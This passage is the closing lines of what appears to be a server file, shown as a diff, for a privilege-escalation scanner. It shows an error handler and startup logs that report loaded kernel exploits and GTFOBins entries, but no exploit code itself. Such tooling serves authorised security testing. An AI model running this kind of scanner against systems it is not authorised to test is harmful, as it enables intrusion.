+  1656→      return Response.json({
+  1657→        error: 'Internal server error',
+  1658→        message: error instanceof Error ? error.message : 'Unknown error'
+  1659→      }, { status: 500, headers: corsHeaders });
+  1660→    }
+  1661→  }
+  1662→});
+  1663→
+  1664→console.log(`[Privesc Scanner] Running on port ${PORT}`);
+  1665→console.log(`[Privesc Scanner] Kernel exploits loaded: ${KERNEL_EXPLOITS.length}`);
+  1666→console.log(`[Privesc Scanner] GTFOBins entries loaded: ${GTFOBINS.length}`);
+  1667→
+  1668→export { server };
+  1669→
